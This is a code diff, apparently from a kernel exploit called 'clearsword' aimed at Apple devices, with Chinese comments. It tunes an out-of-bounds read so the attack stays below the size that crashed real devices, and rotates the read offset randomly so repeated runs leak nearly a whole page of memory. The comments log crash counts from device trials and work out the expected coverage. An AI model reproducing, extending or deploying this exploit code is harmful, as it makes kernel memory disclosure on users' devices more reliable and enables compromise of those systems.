@@ -828,8 +828,9 @@ int clearsword_run(void) {
     ds_log_open_file();
 
     /* 版本标记：一眼确认装的是哪个包 */
-    LOG_K("################ BUILD 57 ################");
-    LOG_K("# build: 57  oob_size=0x1700  map-budget=200000/round  gate=per-round");
+    LOG_K("################ BUILD 58 ################");
+    LOG_K("# build: 58  oob=0xf00  offset-rotate=4  map-budget=200000/round");
+    LOG_K("# fix13: oob_offset 4 选 1 轮换（窗口大小固定 0xf00，多次运行叠加覆盖整页）");
     LOG_K("# fix12: oob_size 0x3f00->0x1700（BUILD56 四次 4/4 崩；二分法找安全窗口）");
     LOG_K("# fix11: oob_size 0xf00->0x3f00（窗口覆盖率 23%->98%；11 次实测实际只读到 1.6~3.7% 内存）");
     LOG_K("# fix10: 单轮 map 预算 100000->200000（BUILD54 三次 10 万次=300页/7.3%覆盖，0/3 命中）");
@@ -863,24 +864,40 @@ int clearsword_run(void) {
     g_ctx.oob_max_attempts = 2;   /* BUILD 49: 回到 BUILD 34 的 2 轮（失败会清理，可安全重试） */
     // 2 pages
     g_ctx.target_file_size = vm_page_size * 2;
-    g_ctx.oob_offset = 0x100;
     /*
-     * BUILD 57：0x3f00 -> 0x1700（窗口覆盖率 36%，写量 0x1800）。
+     * BUILD 58 —— 不再放大窗口，改成「每轮换一个窗口位置」。
      *
-     * BUILD 56 用 0x3f00（写量 0x4000）四次真机 4/4 黑屏/重启，
-     * 说明把整个 cluster 都写进去会让竞态窗口吃掉太多页，必然踩到已回收页。
-     * 本版退到 0x3f00 的一半附近，用二分法找「不崩且覆盖更大」的安全点：
+     * 三次真机已经把窗口大小这条线定死了：
      *   0xf00 = 23%  -> BUILD 53/54/55 共 11 次 0 崩
-     *   0x1700 = 36% -> 本版
+     *   0x1700 = 36% -> BUILD 57 共 3 次 3 崩
      *   0x3f00 = 98% -> BUILD 56 共 4 次 4 崩
+     * 也就是说安全窗口就是 0xf00，往上一点点都会崩。
+     *
+     * 但 0xf00 的问题不是窗口小，而是**每次运行都只看页的同一个位置**
+     * （固定 oob_offset=0x100 -> 永远读 [0x4000,0x4f00)）。
+     * 11 次运行累计下来，页内覆盖率仍然是 23%，没有叠加。
+     *
+     * 本版把 oob_offset 在 4 个位置里随机取：
+     *   0x100  -> [0x4000, 0x4f00)
+     *   0x1000 -> [0x4f00, 0x5e00)
+     *   0x1f00 -> [0x5e00, 0x6d00)
+     *   0x2e00 -> [0x6d00, 0x7c00)
+     * 每次运行的写量仍然是 0xf00（安全），但多次运行会覆盖整页。
+     * 11 次随机后的页内覆盖率 = 1 - 0.75^11 ≈ 96%，而不是固定的 23%。
      *
      * 边界核对（target_file_size = 0x8000）：
-     *   iov_len  = 0x100 + 0x1700 = 0x1800
-     *   iov      = pc_address + [0x3f00, 0x5700) < 0x8000 ✓
-     *   pread    = 0x4000 起 0x1700 -> [0x4000, 0x5700) < 0x8000 ✓
+     *   offset 最大 0x2e00 -> iov_len = 0x2e00 + 0xf00 = 0x3d00
+     *   iov = pc_address + [0x3f00, 0x7c00) < 0x8000 ✓
+     *   pread = 0x3f00+0x2e00 = 0x6d00 起读 0xf00 -> [0x6d00, 0x7c00) ✓
      */
-    g_ctx.oob_size = 0x1700;
+    {
+        static const uint64_t k_oob_offsets[4] = {0x100, 0x1000, 0x1f00, 0x2e00};
+        g_ctx.oob_offset = k_oob_offsets[arc4random_uniform(4)];
+    }
+    g_ctx.oob_size = 0xf00;
     g_ctx.n_of_oob_pages = 2;
+    LOG_K("oob window: offset=0x%llx size=0x%llx（4 选 1 轮换，多次运行覆盖整页）",
+          (unsigned long long)g_ctx.oob_offset, (unsigned long long)g_ctx.oob_size);
 
     arc4random_buf(&g_ctx.random_marker, sizeof(g_ctx.random_marker));
     arc4random_buf(&g_ctx.wired_page_marker, sizeof(g_ctx.wired_page_marker));
